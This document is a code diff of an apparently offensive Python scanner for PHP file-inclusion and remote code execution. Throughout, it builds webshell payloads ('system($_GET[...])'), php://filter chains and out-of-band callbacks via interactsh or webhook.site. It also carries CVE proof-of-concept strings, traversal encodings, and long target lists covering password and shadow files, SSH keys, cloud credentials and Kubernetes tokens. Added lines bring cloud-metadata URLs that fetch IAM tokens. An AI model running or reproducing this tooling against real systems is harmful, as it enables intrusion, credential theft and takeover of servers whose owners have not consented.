@@ -23,10 +23,11 @@ import json
 import math
 import html
 import hashlib
+import subprocess
+import shutil
 from pathlib import Path
 
 
-# pre-compiled regex
 _PASSWD_PATTERNS = [
     re.compile(r'^[a-z_][a-z0-9_-]*:[x*!]:\d+:\d+:'),
     re.compile(r'^[a-z_][a-z0-9_-]*:\$[0-9]\$[a-zA-Z0-9./]+\$:'),
@@ -124,167 +125,127 @@ class HTTPClient:
 
 
 class OOBClient:
-    def __init__(self, base_url: str, poll_interval: float = 2.0, poll_timeout: float = 30.0):
-        self.base_url = base_url.rstrip('/')
-        self.poll_interval = poll_interval
-        self.poll_timeout = poll_timeout
-        self.tokens: Dict[str, Dict] = {}
+    def __init__(self, provider: str = "interactsh", interactsh_binary: Optional[str] = None,
+                 webhook_token: Optional[str] = None):
+        self.provider = provider
+        self.interactsh_binary = interactsh_binary or "interactsh-client"
+        self.webhook_token = webhook_token
         self.session = requests.Session()
         self.session.headers.update({'User-Agent': 'wraphper/2.0.'})
+        self.process: Optional[subprocess.Popen] = None
+        self.domain: Optional[str] = None
+        self.poll_url: Optional[str] = None
+        self.interactions: List[Dict] = []
+        self._ready = False
 
-    def generate_token(self) -> str:
-        token = ''.join(random.choices(string.ascii_lowercase + string.digits, k=12))
-        self.tokens[token] = {'created': time.time(), 'hit': False, 'hit_time': None}
-        return token
-
-    def make_http_payload(self, token: str) -> str:
-        return f"{self.base_url}/{token}"
-
-    def make_dns_payload(self, token: str) -> str:
-        host = urlparse(self.base_url).netloc or self.base_url
-        return f"{token}.{host}"
-
-    def check_hit(self, token: str) -> bool:
-        entry = self.tokens.get(token)
-        if not entry:
-            return False
-        try:
-            r = self.session.get(f"{self.base_url}/check/{token}", timeout=5)
-            if r.status_code == 200 and token in r.text:
-                entry['hit'] = True
-                entry['hit_time'] = time.time()
-                return True
-        except requests.RequestException:
-            pass
-        try:
-            r = self.session.get(f"{self.base_url}/{token}", timeout=5)
-            if r.status_code == 200 and token in r.text:
-                entry['hit'] = True
-                entry['hit_time'] = time.time()
-                return True
-        except requests.RequestException:
-            pass
+    def start(self) -> bool:
+        if self.provider == "interactsh":
+            return self._start_interactsh()
+        elif self.provider == "webhook":
+            return self._start_webhook()
         return False
 
-    def wait_for_hit(self, token: str) -> bool:
-        deadline = time.time() + self.poll_timeout
-        while time.time() < deadline:
-            if self.check_hit(token):
-                return True
-            time.sleep(self.poll_interval)
-        return self.tokens.get(token, {}).get('hit', False)
+    def _start_interactsh(self) -> bool:
+        if not shutil.which(self.interactsh_binary):
+            print("\033[93m[!] interactsh-client not found in PATH. OOB disabled.\033[0m")
+            return False
+        try:
+            self.process = subprocess.Popen(
+                [self.interactsh_binary, "-json", "-v"],
+                stdout=subprocess.PIPE,
+                stderr=subprocess.STDOUT,
+                text=True,
+                bufsize=1,
+            )
+            import threading
+            def _read():
+                for line in self.process.stdout:
+                    try:
+                        data = json.loads(line)
+                        if "domain" in data:
+                            self.domain = data["domain"]
+                            print(f"\033[96m[*] interactsh domain: {self.domain}\033[0m")
+                            self._ready = True
+                        if "full-id" in data:
+                            self.interactions.append(data)
+                    except Exception:
+                        pass
+            threading.Thread(target=_read, daemon=True).start()
+            for _ in range(50):
+                if self._ready:
+                    break
+                time.sleep(0.2)
+            return self._ready
+        except Exception as e:
+            print(f"\033[91m[!] Failed to start interactsh: {e}\033[0m")
+            return False
 
-    def make_payloads(self, token: str) -> List[str]:
-        http_url = self.make_http_payload(token)
-        dns_host = self.make_dns_payload(token)
-        payloads = [
-            f"http://{http_url}",
-            f"php://filter/convert.base64-encode/resource=http://{http_url}",
-            f"php://filter/string.strip_tags/resource=http://{http_url}",
-            f"php://filter/convert.base64-encode/resource={http_url}",
-            f"http://{dns_host}/",
-            f"https://{http_url}",
-            f"ftp://{http_url}",
-        ]
-        return payloads
+    def _start_webhook(self) -> bool:
+        if not self.webhook_token:
+            return False
+        self.domain = f"{self.webhook_token}.webhook.site"
+        self.poll_url = f"https://webhook.site/token/{self.webhook_token}/requests"
+        self._ready = True
+        print(f"\033[96m[*] webhook.site domain: {self.domain}\033[0m")
+        return True
+
+    def generate_payload(self) -> Optional[str]:
+        if not self.domain:
+            return None
+        nonce = ''.join(random.choices(string.ascii_lowercase + string.digits, k=8))
+        if self.provider == "interactsh":
+            return f"{nonce}.{self.domain}"
+        return f"{nonce}.{self.domain}"
+
+    def poll(self) -> List[Dict]:
+        if self.provider == "webhook" and self.poll_url:
+            try:
+                r = self.session.get(self.poll_url, timeout=10)
+                if r.status_code == 200:
+                    data = r.json()
+                    return data.get("data", [])
+            except Exception:
+                pass
+        return self.interactions
+
+    def stop(self):
+        if self.process:
+            self.process.terminate()
+            try:
+                self.process.wait(timeout=5)
+            except Exception:
+                self.process.kill()
 
 
 class PHPFilterChainGenerator:
-    CONVERSIONS = {
-        "0": "convert.iconv.UTF8.UTF16LE|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2",
-        "1": "convert.iconv.ISO88597.UTF16|convert.iconv.RK1048.UCS-4LE|convert.iconv.UTF32.CP1167|convert.iconv.CP9066.CSUCS4",
-        "2": "convert.iconv.L5.UTF-32|convert.iconv.ISO88594.GB13000|convert.iconv.CP949.UTF32BE|convert.iconv.ISO_69372.CP949",
-        "3": "convert.iconv.ISO88594.UTF16|convert.iconv.CP1167.UTF32BE|convert.iconv.L6.UCS-2|convert.iconv.CP1167.UCS-2",
-        "4": "convert.iconv.L5.UTF-32LE|convert.iconv.ISO88594.UTF32LE|convert.iconv.ISO88594.UTF32LE|convert.iconv.ISO88594.UTF32",
-        "5": "convert.iconv.CP869.UTF-32|convert.iconv.MACUK.UCS4|convert.iconv.UTF16BE.866|convert.iconv.MACUKRAINIAN.UCS-4",
-        "6": "convert.iconv.UTF32LE.ISO-IR-149|convert.iconv.ISO_6937-2.UTF16LE|convert.iconv.ISO-IR-149.UTF-16|convert.iconv.UTF-16.UTF-16LE",
-        "7": "convert.iconv.ISO88594.UTF32BE|convert.iconv.ISO_69372.CP1167|convert.iconv.CP860.UCS-4LE",
-        "8": "convert.iconv.ISO88594.UTF32BE|convert.iconv.ISO_69372.UCS-4LE|convert.iconv.ISO_69372.UCS-4BE",
-        "9": "convert.iconv.CP949.ISO_69372|convert.iconv.ISO_69372.UCS-4LE|convert.iconv.L5.UTF-16LE",
-        "A": "convert.iconv.CP1046.UTF32|convert.iconv.L6.UCS-2|convert.iconv.UTF-16LE.T.61-8BIT|convert.iconv.865.UCS-4LE",
-        "B": "convert.iconv.ISO88594.UTF16LE|convert.iconv.UCS-4LE.UTF32LE|convert.iconv.CP1167.UCS-4LE",
-        "C": "convert.iconv.ISO_6937-2.UCS2|convert.iconv.CP1251.UTF16|convert.iconv.L6.UCS-2|convert.iconv.CP1167.UCS-2",
-        "D": "convert.iconv.UTF32.CP1251|convert.iconv.L6.UCS2|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2",
-        "E": "convert.iconv.8859_3.UCS2|convert.iconv.CP9066.CSUCS4|convert.iconv.CP1046.UTF32|convert.iconv.L6.UCS-2",
-        "F": "convert.iconv.CP9066.CSUCS4|convert.iconv.UTF-8.CSISO2022KR|convert.iconv.CP869.UTF-32|convert.iconv.MACUK.UCS4",
-        "G": "convert.iconv.L6.UNICODE|convert.iconv.CP874.LATIN1|convert.iconv.ISO-8859-1.UTF-8",
-        "H": "convert.iconv.L6.UCS2|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2",
-        "I": "convert.iconv.CP949.ISO_69372|convert.iconv.UCS-4LE.UTF32LE|convert.iconv.L5.UTF-32LE",
-        "J": "convert.iconv.ISO_69372.CP949|convert.iconv.CP950.UCS-2|convert.iconv.UTF32BE.UTF32LE",
-        "K": "convert.iconv.CP1252.UCS-2|convert.iconv.UTF32.UTF32LE|convert.iconv.CP950.UCS-2",
-        "L": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.ISO2022KR.UTF16|convert.iconv.UCS-4LE.CP1167|convert.iconv.CP1167.UCS-4LE",
-        "M": "convert.iconv.UTF32BE.CP1251|convert.iconv.L10.UCS2|convert.iconv.CP1251.UTF16LE",
-        "N": "convert.iconv.UTF-16.UTF-16LE|convert.iconv.ISO-IR-149.UTF-16|convert.iconv.ISO_6937-2.UTF16LE",
-        "O": "convert.iconv.UTF8.UTF16LE|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2",
-        "P": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.UTF8.UTF16|convert.iconv.WINDOWS-1252.UCS2|convert.iconv.UCS2.UTF8",
-        "Q": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.L1.UTF7|convert.iconv.UTF8.UTF16",
-        "R": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.L1.UTF7|convert.iconv.UTF8.UTF16|convert.iconv.WINDOWS-1252.UCS2",
-        "S": "convert.iconv.UTF8.UTF16|convert.iconv.WINDOWS-1252.UCS2|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2",
-        "T": "convert.iconv.8859_3.UCS2|convert.iconv.CP9066.CSUCS4|convert.iconv.UCS2.UTF8",
-        "U": "convert.iconv.UTF-8.CSISO2022KR|convert.iconv.UTF8.UTF16LE|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2",
-        "V": "convert.iconv.8859_3.UCS2|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UTF16.UCS2",
-        "W": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.UTF8.UTF16|convert.iconv.WINDOWS-1252.UCS2|convert.iconv.UCS2.UTF8",
-        "X": "convert.iconv.UTF-16LE.UTF8|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UCS2.UTF8",
-        "Y": "convert.iconv.UTF8.UTF16|convert.iconv.WINDOWS-1252.UCS2|convert.iconv.UCS2.UTF8|convert.iconv.UTF8.UTF16LE",
-        "Z": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.ISO2022KR.UTF16|convert.iconv.UTF16BE.UTF16LE|convert.iconv.UTF16LE.UTF8",
-        "a": "convert.iconv.L6.UCS2|convert.iconv.CP9066.CSUCS4|convert.iconv.UCS-4BE.UTF8",
-        "b": "convert.iconv.UTF8.UTF16LE|convert.iconv.UTF8.UTF16BE|convert.iconv.UTF16BE.UTF8",
-        "c": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.ISO2022KR.UTF16|convert.iconv.UTF16.UTF8",
-        "d": "convert.iconv.ISO88594.UTF32|convert.iconv.L5.UTF-32|convert.iconv.UTF32.UTF8",
-        "e": "convert.iconv.ISO88597.UTF16|convert.iconv.RK1048.UCS-4LE|convert.iconv.UTF32.CP1167",
-        "f": "convert.iconv.CP1167.UCS-4LE|convert.iconv.L5.UTF-32LE|convert.iconv.UTF32LE.UTF8",
-        "g": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.ISO2022KR.UTF16|convert.iconv.UTF16BE.UTF8",
-        "h": "convert.iconv.CP1046.UTF32|convert.iconv.L6.UCS-2|convert.iconv.UTF-16LE.T.61-8BIT",
-        "i": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.ISO2022KR.UTF16|convert.iconv.UTF16LE.UTF8",
-        "j": "convert.iconv.ISO88594.UTF16|convert.iconv.CP1167.UTF32BE|convert.iconv.UTF32BE.UTF8",
-        "k": "convert.iconv.ISO88594.UTF16LE|convert.iconv.UCS-4LE.UTF32LE|convert.iconv.UTF32LE.UTF8",
-        "l": "convert.iconv.ISO_69372.UCS-4LE|convert.iconv.UTF32BE.UTF32LE",
-        "m": "convert.iconv.CP949.ISO_69372|convert.iconv.ISO_69372.UCS-4LE|convert.iconv.UCS-4LE.UTF8",
-        "n": "convert.iconv.L6.UCS2|convert.iconv.UCS2.UTF8|convert.iconv.UTF8.UTF16LE",
-        "o": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.L1.UTF7|convert.iconv.UTF8.UTF16",
-        "p": "convert.iconv.UTF8.UTF16|convert.iconv.WINDOWS-1252.UCS2|convert.iconv.UCS2.UTF8",
-        "q": "convert.iconv.CP860.UCS-4LE|convert.iconv.UCS-4LE.UTF32BE|convert.iconv.UTF32BE.UTF8",
-        "r": "convert.iconv.8859_3.UCS2|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UTF16.UCS2",
-        "s": "convert.iconv.CP9066.CSUCS4|convert.iconv.UTF-8.CSISO2022KR|convert.iconv.UTF16.UTF8",
-        "t": "convert.iconv.UTF8.CSISO2022KR|convert.iconv.ISO2022KR.UTF16|convert.iconv.UCS2.UTF8",
-        "u": "convert.iconv.ISO88594.UTF32BE|convert.iconv.ISO_69372.UCS-4LE|convert.iconv.UCS-4LE.UTF8",
-        "v": "convert.iconv.UTF32LE.ISO-IR-149|convert.iconv.ISO-IR-149.UTF-16",
-        "w": "convert.iconv.L5.UTF-32LE|convert.iconv.ISO88594.UTF32LE|convert.iconv.UTF32LE.UTF8",
-        "x": "convert.iconv.UTF8.UTF16LE|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UCS2.UTF8",
-        "y": "convert.iconv.CP949.ISO_69372|convert.iconv.ISO_69372.UCS-4LE",
-        "z": "convert.iconv.ISO88594.UTF32|convert.iconv.ISO88594.UTF32LE|convert.iconv.UTF32LE.UTF8",
-        "+": "convert.iconv.CP1252.UTF32|convert.iconv.L10.UCS2|convert.iconv.UTF32.UTF8",
-        "/": "convert.iconv.L6.UCS2|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2",
-    }
+    def __init__(self, generator_path: Optional[str] = None):
+        self.generator_path = generator_path or "php_filter_chain_generator.py"
+        self._available = shutil.which(self.generator_path) is not None or os.path.isfile(self.generator_path)
 
-    def __init__(self):
-        pass
+    def is_available(self) -> bool:
+        return self._available
 
-    def generate(self, php_code: str) -> str:
-        encoded = base64.b64encode(php_code.encode('utf-8')).decode('utf-8')
-        filters = [
-            "convert.iconv.UTF8.CSISO2022KR",
-            "convert.base64-encode",
-            "convert.iconv.UTF8.UTF7",
-        ]
-        for char in encoded:
-            if char not in self.CONVERSIONS:
-                raise ValueError(f"Unsupported base64 character: {char}")
-            filters.append(self.CONVERSIONS[char])
-            filters.append("convert.base64-decode")
-            filters.append("convert.base64-encode")
-            filters.append("convert.iconv.UTF8.UTF7")
-        filters.pop()
-        filters.append("convert.base64-decode")
-        return "php://filter/" + "|".join(filters) + "/resource=php://temp"
+    def generate(self, php_code: str) -> Optional[str]:
+        if not self._available:
+            return None
+        try:
+            result = subprocess.run(
+                [sys.executable, self.generator_path, "--chain", php_code],
+                capture_output=True, text=True, timeout=30
+            )
+            if result.returncode == 0 and result.stdout.strip():
+                for line in result.stdout.strip().splitlines():
+                    if "php://filter/" in line:
+                        return line.strip()
+        except Exception:
+            pass
+        return None
 
-    def build_shell_payload(self, command: str = "id") -> str:
-        php_code = f"<?php system('{command}');?>"
-        return self.generate(php_code)
+    def build_shell_payload(self, command: str = "id") -> Optional[str]:
+        return self.generate(f"<?php system('{command}');?>")
 
-    def build_webshell_payload(self, param: str = "c") -> str:
-        php_code = f"<?php system($_GET['{param}']);?>"
-        return self.generate(php_code)
+    def build_webshell_payload(self, param: str = "c") -> Optional[str]:
+        return self.generate(f"<?php system($_GET['{param}']);?>")
 
 
 class CVEMapper:
@@ -314,7 +275,6 @@ class CVEMapper:
             ],
             "may_crash_phpfpm": True,
         },
-
         "CVE-2025-49132": {
             "name": "Pterodactyl Panel – LFI via pearcmd.php / filter chains",
             "types": ["LFI", "RCE"],
@@ -335,38 +295,6 @@ class CVEMapper:
                 "php://filter/convert.base64-encode/resource=/usr/local/lib/php/pearcmd.php",
             ],
         },
-
-        "CVE-2025-54068": {
-            "name": "PHP filter chain RCE – generic iconv chain exploitation",
-            "types": ["LFI", "RCE"],
-            "php_min": (7, 0, 0),
-            "php_max": (8, 5, 99),
-            "severity": "high",
-            "description": (
-                "Generic php://filter chain abuse (Synacktiv technique). "
-                "Produces arbitrary bytes via iconv/base64 pipelines. Requires LFI sink only."
-            ),
-            "poc_payloads": [],
-            "requires_filter_chain": True,
-        },
-
-        "CVE-2024-4577": {
-            "name": "PHP CGI argument injection – Windows (php-cgi)",
-            "types": ["RCE"],
-            "php_min": (5, 0, 0),
-            "php_max": (8, 3, 99),
-            "severity": "critical",
-            "description": (
-                "Windows php-cgi argument injection via Best-Fit character mapping. "
-                "Leads to RCE. Only exploitable via web request."
-            ),
-            "poc_payloads": [
-                "?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input",
-                "%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input",
-                "%add+allow_url_include%3d1+%add+auto_prepend_file%3dphp://input",
-            ],
-        },
-
         "CVE-2026-109618": {
             "name": "PHP2Shell – session.upload_progress heap UAF (Chain A: session + LFI)",
             "types": ["LFI", "RCE"],
@@ -389,7 +317,6 @@ class CVEMapper:
             ],
             "requires_sid": True,
         },
-
         "CVE-2026-109619": {
             "name": "PHP2Shell – stale global state UAF (LFI chain)",
             "types": ["LFI", "RCE"],
@@ -411,7 +338,6 @@ class CVEMapper:
             ],
             "requires_sid": True,
         },
-
         "CVE-2026-115560": {
             "name": "PHP2Shell – session serializer mismatch (session-file LFI)",
             "types": ["LFI", "RCE"],
@@ -794,18 +720,14 @@ class ResponseAnalyzer:
             errors['possible_doc_root'] = doc_match.group(1)
         return errors
 
-# passwd cap fixed
     @staticmethod
     def detect_unix_passwd_format(content: str, max_entries: int = 500) -> Tuple[bool, List[str]]:
         if not content:
             return False, []
-
         if not any(m in content for m in _PASSWD_LINE_MARKERS):
             return False, []
-
         text = re.sub(r'<br\s*/?>', '\n', content, flags=re.IGNORECASE)
         text = re.sub(r'<[^>]+>', '', text)
-
         found: List[str] = []
         for line in text.split('\n'):
             line = line.strip()
@@ -817,7 +739,6 @@ class ResponseAnalyzer:
                     break
             if len(found) >= max_entries:
                 break
-
         return len(found) > 0, found
 
     @staticmethod
@@ -870,9 +791,9 @@ class ResponseAnalyzer:
         return False
 
     @staticmethod
-    def has_file_signature(content: str, target: str) -> bool:
+    def has_file_signature(content: str, target: str) -> Optional[bool]:
         if not content or not target:
-            return False
+            return None
         signatures = {
             "/etc/passwd": ["root:x:0:0", "root:*:0:0", "daemon:x:1:1", "nobody:x:"],
             "/etc/shadow": ["root:$", "root:*:", "root:!:"],
@@ -891,12 +812,17 @@ class ResponseAnalyzer:
             ".bash_history": ["cd ", "ls ", "sudo "],
             "id_rsa": ["BEGIN RSA", "BEGIN OPENSSH"],
         }
+        matched_any = False
         for sig_target, sigs in signatures.items():
             if sig_target in target or target.endswith(sig_target):
+                matched_any = True
                 if not sigs:
-                    return len(content) > 10
-                if any(s in content for s in sigs):
+                    if len(content) > 10:
+                        return True
+                elif any(s in content for s in sigs):
                     return True
+        if matched_any:
+            return False
         return None
 
     @staticmethod
@@ -1032,7 +958,19 @@ class Finding:
 class PayloadGenerator:
     TRAVERSALS = [ "../", "..\\", "..//", "....//", "....///", "..;/", "..%2f", "..%5c", "%2e%2e/", "%2e%2e%2f", "..%252f", "..%c0%af", "..%c1%9c", "%252e%252e%252f", "..%00/", "..\x00/", "....\\/", "..%5c..%5c", "..%255c", "%252e%252e%255c", "..%c0%ae%c0%ae/", "..%c0%ae%c0%ae%c0%af", "..%ef%bc%8f", "%ef%bc%8f%ef%bc%8f", "..%252f%252e%252e%252f", "....//....//....//....//", "....\\/....\\/....\\/....\\/", "..%252f..%252f..%252f..%252f", "%252e%252e%252f%252e%252e%252f%252e%252e%252f", "..././", "..%2f..%2f..%2f", "..%c0%2f", "..%c0%5c", "%c0%ae%c0%ae%c0%af", "/%2e%2e%2f%2e%2e%2f%2e%2e%2f", "/%252e%252e%252f%252e%252e%252f", "....//....//....//....//....//....//", "..%252f..%252f..%252f..%252f..%252f..%252f", "%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f", ]
 
-    FILE_TARGETS = [ "/etc/passwd", "/etc/hosts", "/etc/hostname", "/etc/issue", "/etc/shadow", "/etc/group", "/proc/self/environ", "/proc/self/cmdline", "/proc/self/status", "/proc/self/fd/0", "/proc/self/fd/1", "/proc/self/fd/2", "/proc/version", "/proc/cpuinfo", "/proc/meminfo", "/var/log/apache2/access.log", "/var/log/apache2/error.log", "/var/log/nginx/access.log", "/var/log/nginx/error.log", "/var/log/httpd/access_log", "/var/log/httpd/error_log", "/var/log/syslog", "/var/log/messages", "/var/log/auth.log", "/home/carlos/secret", "/home/carlos/.bash_history", "/home/carlos/.ssh/id_rsa", "/root/.ssh/id_rsa", "/var/www/html/index.php", "/var/www/index.php", "/var/www/html/wp-config.php", "C:/Windows/win.ini", "C:/Windows/system.ini", "C:/Windows/System32/drivers/etc/hosts", "C:/xampp/apache/logs/access.log", "C:/xampp/apache/logs/error.log", "C:/wamp/logs/access.log", "C:/wamp/logs/error.log", "C:/Program Files/Apache Group/Apache2/logs/access.log", "/etc/apache2/apache2.conf", "/etc/nginx/nginx.conf", "/etc/httpd/conf/httpd.conf", "/etc/mysql/my.cnf", "/etc/php/7.4/apache2/php.ini", "/etc/php/8.1/cli/php.ini", "/etc/php/8.2/fpm/php.ini", "/var/www/html/.htaccess", "/var/www/.htaccess", "/etc/apache2/sites-available/000-default.conf", "/etc/apache2/sites-enabled/000-default.conf", "/home/carlos/.bashrc", "/home/carlos/.profile", "/root/.bash_history", "/root/.bashrc", ".env", "/var/www/html/.env", "/var/www/.env", "/app/.env", "/srv/app/.env", "/opt/app/.env", "/var/www/html/config.php", "/var/www/html/configuration.php", "/var/www/html/settings.php", "/var/www/html/config/database.php", "/var/www/html/config/app.php", "/var/www/html/wp-config.php.bak", "/var/www/html/.git/config", "/var/www/html/.git/HEAD", "/var/www/html/composer.json", "/var/www/html/package.json", "/var/www/html/.aws/credentials", "/root/.aws/credentials", "/home/user/.aws/credentials", "/root/.ssh/id_ed25519", "/root/.ssh/id_ecdsa", "/home/*/.ssh/id_ed25519", "/etc/ssh/ssh_host_rsa_key", "/etc/ssh/ssh_host_ed25519_key", "/proc/self/maps", "/proc/self/mountinfo", "/proc/self/cgroup", "/proc/net/tcp", "/proc/net/arp", "/etc/resolv.conf", "/etc/crontab", "/var/spool/cron/crontabs/root", "/var/spool/cron/root", "/etc/kubernetes/admin.conf", "/run/secrets/kubernetes.io/serviceaccount/token", "/var/run/secrets/kubernetes.io/serviceaccount/token", ]
+    FILE_TARGETS = [ "/etc/passwd", "/etc/hosts", "/etc/hostname", "/etc/issue", "/etc/shadow", "/etc/group", "/proc/self/environ", "/proc/self/cmdline", "/proc/self/status", "/proc/self/fd/0", "/proc/self/fd/1", "/proc/self/fd/2", "/proc/version", "/proc/cpuinfo", "/proc/meminfo", "/var/log/apache2/access.log", "/var/log/apache2/error.log", "/var/log/nginx/access.log", "/var/log/nginx/error.log", "/var/log/httpd/access_log", "/var/log/httpd/error_log", "/var/log/syslog", "/var/log/messages", "/var/log/auth.log", "/home/carlos/secret", "/home/carlos/.bash_history", "/home/carlos/.ssh/id_rsa", "/root/.ssh/id_rsa", "/var/www/html/index.php", "/var/www/index.php", "/var/www/html/wp-config.php", "C:/Windows/win.ini", "C:/Windows/system.ini", "C:/Windows/System32/drivers/etc/hosts", "C:/xampp/apache/logs/access.log", "C:/xampp/apache/logs/error.log", "C:/wamp/logs/access.log", "C:/wamp/logs/error.log", "C:/Program Files/Apache Group/Apache2/logs/access.log", "/etc/apache2/apache2.conf", "/etc/nginx/nginx.conf", "/etc/httpd/conf/httpd.conf", "/etc/mysql/my.cnf", "/etc/php/7.4/apache2/php.ini", "/etc/php/8.1/cli/php.ini", "/etc/php/8.2/fpm/php.ini", "/var/www/html/.htaccess", "/var/www/.htaccess", "/etc/apache2/sites-available/000-default.conf", "/etc/apache2/sites-enabled/000-default.conf", "/home/carlos/.bashrc", "/home/carlos/.profile", "/root/.bash_history", "/root/.bashrc", ".env", "/var/www/html/.env", "/var/www/.env", "/app/.env", "/srv/app/.env", "/opt/app/.env", "/var/www/html/config.php", "/var/www/html/configuration.php", "/var/www/html/settings.php", "/var/www/html/config/database.php", "/var/www/html/config/app.php", "/var/www/html/wp-config.php.bak", "/var/www/html/.git/config", "/var/www/html/.git/HEAD", "/var/www/html/composer.json", "/var/www/html/package.json", "/var/www/html/.aws/credentials", "/root/.aws/credentials", "/home/user/.aws/credentials", "/root/.ssh/id_ed25519", "/root/.ssh/id_ecdsa", "/etc/ssh/ssh_host_rsa_key", "/etc/ssh/ssh_host_ed25519_key", "/proc/self/maps", "/proc/self/mountinfo", "/proc/self/cgroup", "/proc/net/tcp", "/proc/net/arp", "/etc/resolv.conf", "/etc/crontab", "/var/spool/cron/crontabs/root", "/var/spool/cron/root", "/etc/kubernetes/admin.conf", "/run/secrets/kubernetes.io/serviceaccount/token", "/var/run/secrets/kubernetes.io/serviceaccount/token", ]
+
+    CLOUD_METADATA_PAYLOADS = [
+        "http://169.254.169.254/latest/meta-data/",
+        "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+        "http://169.254.169.254/latest/meta-data/iam/security-credentials/admin",
+        "http://169.254.169.254/latest/user-data",
+        "http://metadata.google.internal/computeMetadata/v1/",
+        "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+        "http://metadata.google.internal/computeMetadata/v1/?recursive=true&alt=json",
+        "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+        "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/",
+    ]
 
     FILTER_CHAINS = [ "convert.base64-encode", "convert.base64-decode", "string.rot13", "string.toupper", "string.tolower", "string.strip_tags", "convert.iconv.utf-8.utf-16", "convert.iconv.utf-16.utf-8", "convert.iconv.UTF8.CSISO2022KR", "convert.iconv.CSISO2022KR.UTF8", "convert.quoted-printable-encode", "convert.quoted-printable-decode", "zlib.deflate", "zlib.inflate", "bzip2.compress", "bzip2.decompress", "convert.iconv.ISO-8859-1.UTF-8", "convert.iconv.UTF-8.ISO-8859-1", "string.rot13|convert.base64-encode", "convert.base64-encode|convert.base64-decode", "convert.iconv.utf-8.utf-16|convert.base64-encode", "convert.iconv.utf-16.utf-8|convert.base64-decode", "zlib.deflate|convert.base64-encode", "convert.iconv.utf-8.utf-16|convert.iconv.utf-16.utf-8", "string.rot13|convert.iconv.utf-8.utf-16", ]
 
@@ -1044,18 +982,11 @@ class PayloadGenerator:
 
     COMMON_EXTENSIONS = [ ".php", ".html", ".inc", ".jpg", ".jpeg", ".png", ".gif", ".txt", ".xml", ".json", ".pdf", ".doc", ".tmp", ".bak", ".php5", ".phtml", ".phar", ".shtml", ".asp", ".aspx" ]
 
-    WRAPWRAP_PREFIXES = [
-        "<?php system($_GET['c']);?>",
-        "<?php echo file_get_contents('/etc/passwd');?>",
-        "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>",
-        "<?php $a=$_GET['a'];system($a);?>",
-    ]
-
     def __init__(self, custom_files: Optional[List[str]] = None, target_dir: Optional[str] = None,
                  intensity: str = "normal", smart_mode: bool = False, doc_root: Optional[str] = None,
                  cve_payloads: Optional[List[str]] = None, enable_filter_chain: bool = True,
                  rce_command: str = "id", oob_payloads: Optional[List[str]] = None,
-                 session_id: Optional[str] = None):
+                 session_id: Optional[str] = None, filter_chain_generator: Optional[PHPFilterChainGenerator] = None):
         self.custom_files = custom_files
         self.target_dir = target_dir
         self.intensity = intensity
@@ -1066,6 +997,7 @@ class PayloadGenerator:
         self.rce_command = rce_command
         self.oob_payloads = oob_payloads or []
         self.session_id = session_id
+        self.filter_chain_generator = filter_chain_generator
 
     def generate_path_variants(self, file_path: str) -> List[str]:
         variants = set()
@@ -1078,10 +1010,8 @@ class PayloadGenerator:
         for i in [10, 15, 20]:
             if self.intensity == "aggressive":
                 variants.add(("../" * i) + file_path)
-        web_roots = [ "/var/www/html/", "/var/www/", "/var/www/images/", "/var/www/upload/", "/usr/local/apache2/htdocs/", "/home/*/public_html/", "/opt/lampp/htdocs/", "/srv/http/", "/usr/share/nginx/html/", ]
+        web_roots = [ "/var/www/html/", "/var/www/", "/var/www/images/", "/var/www/upload/", "/usr/local/apache2/htdocs/", "/opt/lampp/htdocs/", "/srv/http/", "/usr/share/nginx/html/", ]
         for root in web_roots:
-            if "*" in root:
-                continue
             variants.add(root + file_path)
             variants.add(root + "../../.." + file_path)
             variants.add(root + "../../../.." + file_path)
@@ -1171,7 +1101,7 @@ class PayloadGenerator:
         variants = set()
         clean_path = file_path.lstrip('/')
         path_no_ext = clean_path.rsplit('.', 1)[0] if '.' in clean_path else clean_path
